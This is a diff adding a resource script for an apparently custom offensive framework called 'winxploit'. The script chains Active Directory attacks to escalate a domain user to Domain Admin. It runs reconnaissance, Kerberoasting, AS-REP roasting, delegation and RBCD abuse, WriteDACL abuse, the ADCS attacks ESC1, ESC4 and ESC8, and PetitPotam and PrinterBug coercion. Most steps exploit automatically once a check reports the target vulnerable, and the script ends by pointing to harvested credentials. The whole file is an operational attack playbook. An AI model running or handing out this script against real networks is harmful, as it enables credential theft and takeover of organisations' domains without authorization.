@@ -1,0 +1,235 @@
+# ==========================================================================
+# domain_takeover.wxrc - Domain Escalation Playbook
+# ==========================================================================
+#
+# Executes a series of Active Directory attack techniques to escalate
+# from a standard domain user to Domain Admin.  Progresses through
+# Kerberos attacks, delegation abuse, ACL exploitation, ADCS abuse,
+# and coercion attacks.
+#
+# Required variables:
+#   SESSION    - Active session ID with domain user credentials
+#   RHOST      - Domain Controller IP address
+#   DOMAIN     - Target AD domain (e.g. corp.local)
+#
+# Usage:
+#   winxploit > set DOMAIN corp.local
+#   winxploit > resource scripts/domain_takeover.wxrc
+# ==========================================================================
+
+on_error continue
+set_var AD_DELAY 5
+set_var DC_HOST ${RHOST}
+
+echo [*] =====================================================
+echo [*]  Domain Escalation Playbook
+echo [*]  Domain: ${DOMAIN}
+echo [*]  Domain Controller: ${DC_HOST}
+echo [*]  Session: ${SESSION}
+echo [*]  Date: ${DATE}
+echo [*]  Operator: ${USER}
+echo [*] =====================================================
+
+# --- Phase 1: Domain Reconnaissance --------------------------------------
+echo [*] Phase 1: Active Directory reconnaissance
+echo [*] ---------------------------------------------------------
+
+use recon/ad/domain_info
+set RHOST ${DC_HOST}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+use recon/ad/trust_enum
+set RHOST ${DC_HOST}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+use recon/ad/privileged_groups
+set RHOST ${DC_HOST}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+# --- Phase 2: Kerberos Attacks -------------------------------------------
+echo [*] Phase 2: Kerberos-based attacks
+echo [*] ---------------------------------------------------------
+
+use ad/kerberos/kerberoast
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+use ad/kerberos/asreproast
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+# --- Phase 3: Delegation Abuse ------------------------------------------
+echo [*] Phase 3: Delegation abuse
+echo [*] ---------------------------------------------------------
+
+use ad/delegation/unconstrained
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+back
+
+sleep ${AD_DELAY}
+
+use ad/delegation/constrained
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+back
+
+sleep ${AD_DELAY}
+
+use ad/delegation/rbcd
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] Resource-Based Constrained Delegation is exploitable
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+# --- Phase 4: ACL Abuse -------------------------------------------------
+echo [*] Phase 4: ACL-based privilege escalation
+echo [*] ---------------------------------------------------------
+
+use ad/acl/dacl_abuse
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+run
+back
+
+sleep ${AD_DELAY}
+
+use ad/acl/writedacl
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] WriteDACL abuse path found
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+# --- Phase 5: ADCS Abuse ------------------------------------------------
+echo [*] Phase 5: Active Directory Certificate Services abuse
+echo [*] ---------------------------------------------------------
+
+use ad/adcs/esc1
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] ESC1 vulnerable template found -- exploiting
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+use ad/adcs/esc4
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] ESC4 vulnerable template found -- exploiting
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+use ad/adcs/esc8
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] ESC8 (NTLM relay to ADCS) available
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+# --- Phase 6: Coercion Attacks ------------------------------------------
+echo [*] Phase 6: Authentication coercion attacks
+echo [*] ---------------------------------------------------------
+
+use ad/coercion/petitpotam
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] PetitPotam coercion available
+    run
+endif
+
+back
+
+sleep ${AD_DELAY}
+
+use ad/coercion/printerbug
+set RHOST ${DC_HOST}
+set DOMAIN ${DOMAIN}
+set SESSION ${SESSION}
+check
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] PrinterBug coercion available
+    run
+endif
+
+back
+
+# --- Summary --------------------------------------------------------------
+echo [*] =====================================================
+echo [*]  Domain escalation playbook complete
+echo [*]  Check 'creds' for harvested credentials
+echo [*]  Check 'sessions -l' for elevated sessions
+echo [*]  Domain: ${DOMAIN}
+echo [*] =====================================================
